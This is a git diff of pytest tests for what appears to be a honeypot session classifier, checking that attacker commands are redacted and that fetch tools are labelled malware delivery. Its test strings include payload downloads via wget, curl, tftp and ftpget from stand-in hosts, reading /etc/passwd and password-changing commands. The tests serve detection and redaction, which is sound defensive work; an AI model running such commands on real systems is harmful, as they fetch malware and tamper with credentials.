@@ -1,3 +1,4 @@
+import time
 from datetime import datetime, timezone
 from pathlib import Path
 
@@ -7,8 +8,10 @@ from pydantic import ValidationError
 from backend.catalog import ATTACK_TYPES
 from backend.classify.rules import classify_rules
 from backend.classify.session import (
+    FETCH_COMMAND,
     MAX_COMMANDS,
     WITHHELD,
+    WITHHELD_FETCH,
     defang,
     evidence,
     safe_command,
@@ -73,8 +76,8 @@ def test_a_password_inside_a_url_or_a_curl_option_never_survives():
     assert "hunter2" not in command and "admin" not in command
     assert command == "wget fxp://[credentials removed]@10[.]0[.]0[.]5/payload"
     assert "hunter2" not in safe_text("http://root:hunter2@evil.example/x")
-    assert safe_command("curl -u root:hunter2 http://a.b/c") == WITHHELD
-    assert safe_command("curl --user root:hunter2 http://a.b/c") == WITHHELD
+    assert safe_command("curl -u root:hunter2 http://a.b/c") == WITHHELD_FETCH
+    assert safe_command("curl --user root:hunter2 http://a.b/c") == WITHHELD_FETCH
 
 
 def test_options_that_look_like_curl_flags_but_are_not_passwords_are_kept():
@@ -225,3 +228,98 @@ def test_an_event_with_an_analysis_round_trips():
 def test_the_folder_for_local_data_is_not_committed():
     ignored = (ROOT / ".gitignore").read_text(encoding="utf-8").splitlines()
     assert "/local/" in ignored
+
+
+def commands_record(make_record, *commands):
+    return make_record(commands=list(commands), commands_total=len(commands), login_attempts=1)
+
+
+def test_a_fetch_hidden_behind_a_credential_word_is_still_seen_by_the_rules(make_record):
+    for command in (
+        "wget http://203.0.113.9/secret.sh",
+        "curl http://203.0.113.9/get?token=ab12",
+        "wget --password=abc http://203.0.113.9/x",
+    ):
+        shown = safe_command(command)
+        assert shown == WITHHELD_FETCH
+        assert "203" not in shown and "secret" not in shown and "token" not in shown
+        verdict = classify_rules(commands_record(make_record, shown))
+        assert verdict.label == "malware_delivery"
+        assert verdict.reasons == ["a command tries to fetch a file"]
+    assert safe_command("echo root:pw|chpasswd") == WITHHELD
+    assert ";" not in WITHHELD_FETCH and "<" not in WITHHELD_FETCH
+
+
+def test_a_command_that_runs_a_fetch_tool_is_a_fetch(make_record):
+    for command in (
+        "wget http://a.b/x",
+        "/usr/bin/wget -q http://a.b/x",
+        "busybox wget http://a.b/x",
+        "cd /tmp && wget http://a.b/x",
+        'sh -c "wget http://a.b/x"',
+        "$(curl http://a.b/x)",
+        "`curl http://a.b/x`",
+        "timeout 10 wget http://a.b/x",
+        "env X=1 wget http://a.b/x",
+        "sudo curl http://a.b/x",
+        "nohup wget http://a.b/x &",
+        "tftp -g -r x 203.0.113.9",
+        "ftpget -u a -p b host x",
+    ):
+        assert classify_rules(commands_record(make_record, command)).label == "malware_delivery"
+
+
+def test_a_command_that_only_mentions_a_fetch_tool_is_not_a_fetch(make_record):
+    for command in (
+        "which curl",
+        "command -v wget",
+        "echo curl",
+        "cat /usr/bin/curl-config",
+        "ls /bin | grep tftp",
+    ):
+        assert classify_rules(commands_record(make_record, command)).label == "post_login_commands"
+
+
+def test_a_session_with_only_a_fetch_command_does_not_say_zero_downloads(make_record):
+    verdict = classify_rules(commands_record(make_record, "wget http://a.b/x"))
+    assert verdict.reasons == ["a command tries to fetch a file"]
+    both = classify_rules(
+        make_record(downloads=["hxxp://a[.]b/x"], commands=["wget x"], commands_total=1)
+    )
+    assert both.reasons == ["1 file download recorded", "a command tries to fetch a file"]
+
+
+def test_text_from_an_attacker_cannot_make_the_fetch_pattern_slow():
+    for hostile in (
+        "/" * 200 + "x",
+        "a/" * 100,
+        "env " + "=" * 190,
+        "sudo " * 40 + "x",
+        ";" * 5000,
+        "(" * 5000,
+        "env a=b " * 600,
+        "/" * 100_000 + " password",
+    ):
+        started = time.perf_counter()
+        FETCH_COMMAND.search(hostile[:5000])
+        safe_command(hostile)
+        assert time.perf_counter() - started < 1.0
+
+
+def test_a_fetch_on_a_later_line_of_one_command_is_still_a_fetch(make_record):
+    for command in ("cd /tmp\nwget http://a.b/x", "cat /etc/passwd\nwget http://a.b/x"):
+        shown = safe_command(command)
+        assert classify_rules(commands_record(make_record, shown)).label == "malware_delivery"
+
+
+def test_a_quoted_word_or_a_longer_name_is_not_a_fetch(make_record):
+    for command in ('echo "wget is missing"', "curl-config --version", "ls wget.sh"):
+        assert classify_rules(commands_record(make_record, command)).label == "post_login_commands"
+    for command in ("sh -c 'curl http://a.b/x'", 'bash -c "wget http://a.b/x"', 'eval "wget x"'):
+        assert classify_rules(commands_record(make_record, command)).label == "malware_delivery"
+
+
+def test_reading_the_passwd_file_is_kept_but_the_passwd_command_is_withheld():
+    assert safe_command("cat /etc/passwd") == "cat /etc/passwd"
+    assert safe_command("passwd root") == WITHHELD
+    assert safe_command("echo x | chpasswd") == WITHHELD
